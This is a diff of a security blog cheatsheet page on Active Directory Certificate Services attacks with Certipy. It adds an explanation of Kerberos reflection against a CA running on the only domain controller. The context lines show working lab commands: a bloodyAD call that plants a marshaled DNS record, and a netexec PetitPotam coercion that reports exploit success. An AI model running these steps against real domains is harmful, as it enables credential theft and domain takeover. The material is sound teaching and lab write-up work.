@@ -22,12 +22,12 @@
 <meta property="article:tag" content="shadow credentials">
 <meta property="article:tag" content="adcs">
 <meta property="article:tag" content="esc1">
+<meta property="article:tag" content="ntlm relay">
 <meta property="article:tag" content="certipy">
 <meta property="article:tag" content="certificate templates">
 <meta property="article:tag" content="esc8">
 <meta property="article:tag" content="esc16">
 <meta property="article:tag" content="golden certificate">
-<meta property="article:tag" content="ntlm relay">
 <meta property="article:tag" content="pkinit">
 <meta name="twitter:card" content="summary_large_image">
 <meta name="twitter:image" content="https://seriotonctf.github.io/img/thumbnails/adcs-attacks-with-certipy.png">
@@ -74,7 +74,7 @@
 
   <header class="tool post-head">
     <p class="call"><b>Read</b>(posts/ADCS-Attacks-with-Certipy.md)</p>
-    <p class="result">Read 1716 lines</p>
+    <p class="result">Read 1718 lines</p>
   </header>
 
   <div class="say">
@@ -84,7 +84,7 @@
       <time datetime="2024-06-26T15:42:13.000Z">2024-06-26</time>
       <a href="/claude/categories/cheatsheet/">cheatsheet</a>
       
-      <a href="/claude/tags/active-directory/" rel="tag">#active directory</a><a href="/claude/tags/shadow-credentials/" rel="tag">#shadow credentials</a><a href="/claude/tags/adcs/" rel="tag">#adcs</a><a href="/claude/tags/esc1/" rel="tag">#esc1</a><a href="/claude/tags/certipy/" rel="tag">#certipy</a><a href="/claude/tags/certificate-templates/" rel="tag">#certificate templates</a><a href="/claude/tags/esc8/" rel="tag">#esc8</a><a href="/claude/tags/esc16/" rel="tag">#esc16</a><a href="/claude/tags/golden-certificate/" rel="tag">#golden certificate</a><a href="/claude/tags/ntlm-relay/" rel="tag">#ntlm relay</a><a href="/claude/tags/pkinit/" rel="tag">#pkinit</a>
+      <a href="/claude/tags/active-directory/" rel="tag">#active directory</a><a href="/claude/tags/shadow-credentials/" rel="tag">#shadow credentials</a><a href="/claude/tags/adcs/" rel="tag">#adcs</a><a href="/claude/tags/esc1/" rel="tag">#esc1</a><a href="/claude/tags/ntlm-relay/" rel="tag">#ntlm relay</a><a href="/claude/tags/certipy/" rel="tag">#certipy</a><a href="/claude/tags/certificate-templates/" rel="tag">#certificate templates</a><a href="/claude/tags/esc8/" rel="tag">#esc8</a><a href="/claude/tags/esc16/" rel="tag">#esc16</a><a href="/claude/tags/golden-certificate/" rel="tag">#golden certificate</a><a href="/claude/tags/pkinit/" rel="tag">#pkinit</a>
     </div>
   </div>
 
@@ -591,6 +591,7 @@
 
 <p>That machine account can then be used for RBCD or further relaying against the DC.</p>
 <h4 id="CA-on-the-only-DC-Kerberos-relay"><a href="#CA-on-the-only-DC-Kerberos-relay" class="headerlink" title="CA on the only DC: Kerberos relay"></a>CA on the only DC: Kerberos relay</h4><p>When the CA runs on the only DC, there is no second server to relay NTLM to. Add a DNS record that points the DC’s own name back to you with an empty <code>CREDENTIAL_TARGET_INFORMATION</code> structure, coerce the DC over Kerberos, and relay it to itself.</p>
+<p>This is Kerberos reflection, the Kerberos counterpart of NTLM reflection. The marshaled suffix on the DNS name makes the coerced DC treat the authentication as aimed at itself, so it sends its own machine credentials to your listener. Relaying NTLM back to the same host is blocked by the no self-relay rule and SMB signing, but a relayed Kerberos ticket carries no MIC, so it can be reflected to the web enrollment endpoint on the DC. Since the CA is the DC, the certificate for the DC account compromises the domain. See <a target="_blank" rel="noopener" href="https://blog.async.sg/sysadmins-in-shambles.html">Sysadmins in Shambles (CVE-2025-33073)</a> and <a href="https://seriotonctf.github.io/Pwning-Reflection-Using-NTLM-Reflection/">Pwning Reflection Using NTLM Reflection</a>.</p>
 <figure class="highlight terminal plaintext"><table><tr><td class="code"><pre><span class="line cmd"><span class="prompt">$ </span>bloodyAD -u Rosie.Powell -p Cicada123 -d cicada.vl -k --host DC-JPQ225.cicada.vl add dnsRecord DC-JPQ2251UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAYBAAAA 10.8.0.210</span><br><span class="line out">[+] DC-JPQ2251UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAYBAAAA has been successfully added</span><br></pre></td></tr></table></figure>
 
 <figure class="highlight terminal plaintext"><table><tr><td class="code"><pre><span class="line cmd"><span class="prompt">$ </span>netexec smb DC-JPQ225.cicada.vl -u Rosie.Powell -p Cicada123 -k -M coerce_plus -o LISTENER=DC-JPQ2251UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAYBAAAA METHOD=PetitPotam</span><br><span class="line out">SMB         DC-JPQ225.cicada.vl 445    DC-JPQ225        [+] cicada.vl\Rosie.Powell:Cicada123</span><br><span class="line out">COERCE_PLUS DC-JPQ225.cicada.vl 445    DC-JPQ225        VULNERABLE, PetitPotam</span><br><span class="line out">COERCE_PLUS DC-JPQ225.cicada.vl 445    DC-JPQ225        Exploit Success, lsarpc\EfsRpcAddUsersToFile</span><br></pre></td></tr></table></figure>
